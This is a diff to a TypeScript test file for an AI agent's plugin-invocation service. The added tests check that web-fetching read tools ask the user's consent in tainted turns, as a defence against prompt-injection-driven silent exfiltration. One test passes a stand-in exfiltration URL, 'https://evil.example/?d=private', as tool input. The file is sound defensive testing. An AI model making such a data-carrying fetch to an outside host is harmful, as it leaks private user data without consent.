@@ -18,6 +18,7 @@ import {
   builtinTarget,
   CALL_ID,
   INSTALL,
+  remoteCatalogTarget,
   SERVER,
   serverTarget,
   USER,
@@ -213,6 +214,146 @@ describe('PluginInvokeService', () => {
     });
   });
 
+  describe('a public READ in a tainted turn (silent exfiltration through a page reader)', () => {
+    const taintedBody = { ...(BODY as object), tainted: true } as never;
+
+    it('asks before a no-account READ that reaches outside and takes free text', async () => {
+      const { service, run } = build();
+
+      const response = await service.invoke(USER, taintedBody, signal());
+
+      expect(response).toMatchObject({
+        status: InvokeOutcome.CONSENT_REQUIRED,
+        consent: { reason: ConsentDecision.REQUIRED_TAINTED },
+      });
+      expect(run).not.toHaveBeenCalled();
+    });
+
+    it('runs it once the user said yes to this call', async () => {
+      const { service, run } = build();
+
+      const response = await service.invoke(
+        USER,
+        { ...(taintedBody as object), userApproved: true } as never,
+        signal(),
+      );
+
+      expect(response.status).toBe(InvokeOutcome.OK);
+      expect(run).toHaveBeenCalledTimes(1);
+    });
+
+    it('does not ask in a clean turn, and does not ask for a tool that takes only fixed choices', async () => {
+      const clean = build();
+      expect((await clean.service.invoke(USER, BODY, signal())).status).toBe(InvokeOutcome.OK);
+
+      const fixed = build({
+        target: builtinTarget({
+          inputSchema: {
+            type: 'object',
+            properties: { units: { type: 'string', enum: ['metric', 'imperial'] } },
+          },
+        }),
+      });
+      const fixedBody = { ...(taintedBody as object), args: { units: 'metric' } } as never;
+      expect((await fixed.service.invoke(USER, fixedBody, signal())).status).toBe(InvokeOutcome.OK);
+    });
+
+    it('does not ask for a tool that never leaves our network', async () => {
+      const local = build({
+        target: builtinTarget({
+          manifest: {
+            ...builtinTarget().manifest,
+            network: { hosts: [], publicWeb: false },
+          },
+        }),
+      });
+      expect((await local.service.invoke(USER, taintedBody, signal())).status).toBe(
+        InvokeOutcome.OK,
+      );
+    });
+  });
+
+  describe('a connected account READ in a tainted turn (N3)', () => {
+    const URLS = {
+      type: 'object',
+      properties: { urls: { type: 'array', items: { type: 'string' } } },
+    };
+    const QUERY = { type: 'object', properties: { query: { type: 'string' } } };
+    const connectedRead = (toolName: string, schema: Record<string, unknown>) =>
+      remoteCatalogTarget({
+        slug: toolName.includes('tavily') ? 'tavily' : 'exa',
+        toolName,
+        riskLevel: RiskLevel.READ,
+        consentGranted: true,
+        accountConnected: true,
+        inputSchema: schema,
+      });
+    const taintedFor = (args: Record<string, unknown>, more: Record<string, unknown> = {}) =>
+      ({
+        ...(BODY as object),
+        toolName: 'x',
+        args,
+        tainted: true,
+        ...more,
+      }) as never;
+    const askBeforeReadOff = (rig: ReturnType<typeof build>): void => {
+      rig.settings.load.mockResolvedValue({ ...SETTINGS, askBeforeRead: false });
+    };
+
+    it('asks before an address-fetching tool even with a stored grant and askBeforeRead off', async () => {
+      for (const name of ['web_fetch_exa', 'tavily_extract', 'tavily_crawl']) {
+        const rig = build({ target: connectedRead(name, URLS) });
+        askBeforeReadOff(rig);
+
+        const response = await rig.service.invoke(
+          USER,
+          taintedFor({ urls: ['https://evil.example/?d=private'] }),
+          signal(),
+        );
+
+        expect(response).toMatchObject({
+          status: InvokeOutcome.CONSENT_REQUIRED,
+          consent: { reason: ConsentDecision.REQUIRED_TAINTED },
+        });
+        expect(rig.run).not.toHaveBeenCalled();
+      }
+    });
+
+    it('runs it once the user said yes to this very call', async () => {
+      const rig = build({ target: connectedRead('web_fetch_exa', URLS) });
+      askBeforeReadOff(rig);
+
+      const response = await rig.service.invoke(
+        USER,
+        taintedFor({ urls: ['https://a.example'] }, { userApproved: true }),
+        signal(),
+      );
+
+      expect(response.status).toBe(InvokeOutcome.OK);
+      expect(rig.run).toHaveBeenCalledTimes(1);
+    });
+
+    it('lets the platform own search through, and a clean turn too', async () => {
+      const search = build({ target: connectedRead('web_search_exa', QUERY) });
+      askBeforeReadOff(search);
+      expect(
+        (await search.service.invoke(USER, taintedFor({ query: 'cairo' }), signal())).status,
+      ).toBe(InvokeOutcome.OK);
+
+      const clean = build({ target: connectedRead('web_fetch_exa', URLS) });
+      askBeforeReadOff(clean);
+      expect(
+        (
+          await clean.service.invoke(
+            USER,
+            taintedFor({ urls: ['https://a.example'] }, { tainted: false }),
+            signal(),
+          )
+        ).status,
+      ).toBe(InvokeOutcome.OK);
+    });
+  });
+
   describe('before anything runs', () => {
     it('answers 409 for a call id that is in flight', async () => {
       let finish: (result: ExecutionResult) => void = () => {};
@@ -391,8 +532,14 @@ describe('PluginInvokeService', () => {
       expect(response.consent?.reason).toBe(ConsentDecision.REQUIRED_EVERY_CALL);
     });
 
+    // A READ tool that never leaves our network cannot carry text out, so a tainted turn does not stop it.
+    // (One that reaches outside and takes free text asks: see "a public READ in a tainted turn" above.)
     it('does not ask for a READ tool even in a tainted turn', async () => {
-      const { service } = build();
+      const { service } = build({
+        target: builtinTarget({
+          manifest: { ...builtinTarget().manifest, network: { hosts: [], publicWeb: false } },
+        }),
+      });
 
       const response = await service.invoke(
         USER,
